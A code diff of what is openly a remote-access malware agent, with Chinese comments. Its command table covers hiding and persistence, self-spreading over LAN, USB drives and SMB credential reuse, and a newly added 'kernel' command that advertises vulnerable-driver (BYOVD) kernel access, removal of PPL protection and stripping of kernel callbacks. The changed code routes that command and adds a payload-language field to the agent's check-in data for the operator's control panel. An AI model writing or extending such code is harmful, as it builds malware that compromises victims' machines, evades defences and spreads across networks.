@@ -105,6 +105,12 @@ CMD_HELP = [
      "迁移到隐藏目录，加 hidden+system 属性，重装持久化并删原文件", "hide"),
     ("驻留与隐蔽", "packinfo", "packinfo", "查看加壳 / 构建信息", "packinfo"),
 
+    ("内核与驱动", "kernel",
+     "kernel action=status|host|load|unload|dev|ppl|cb|mods [svc=] [sys=] [path=] [ioctl=] [proc=] [wipe=0|1]",
+     "服务宿主伪装 / NtLoadDriver 加载驱动 / BYOVD 拿内核读写 / "
+     "查卸 PPL / 摘内核回调。仅 C# 载荷支持，Python 版没有这一层",
+     "kernel action=status"),
+
     ("传播", "spread", "spread mode=lan|usb|smb [host=] [user=] [pass=]",
      "lan 扫本机 /24；usb 监控 U 盘插入自动投放；smb 凭据复用横向", "spread lan"),
 
@@ -556,6 +562,14 @@ class Executor:
     def run(self, cmd, args, emit):
         fn = getattr(self, "_cmd_" + cmd, None)
         if fn is None:
+            # kernel 是 C# 载荷独有的。Python 版没有 Win32 API 那一层，
+            # 报「未知命令」会让人以为是版本旧了，其实是架构上就没有。
+            if cmd == "kernel":
+                emit(("kernel 只有 C# 载荷有。Python 版走的是纯标准库，"
+                      "没有 Win32 API 和驱动加载能力。\n"
+                      "要用内核层功能，构建时选 cs 语言重新生成载荷。").encode(),
+                     eof=True, status=3)
+                return
             # 基础版只带核心命令；其余能力靠 extend 运行时注入。
             # 找不到时给出明确指引，而不是一句「未知命令」。
             hint = ""
@@ -1149,6 +1163,11 @@ class Agent:
             "jitter": self.jitter,
             "parent": self.cfg.get("parent", ""),
             "ver": "1.0.0",
+            # 上报载荷轨。C# 版注册包里带 "cs"，这里补上 "py"。
+            # 图形界面靠这个字段决定哪些命令按钮该亮——Python 轨没有
+            # 内核层、注入、提权那一套，不分轨的话操作员会一直点到
+            # 「未知命令」。
+            "lang": "py",
         }
 
     # ------------------------------------------------------------- 运行 --
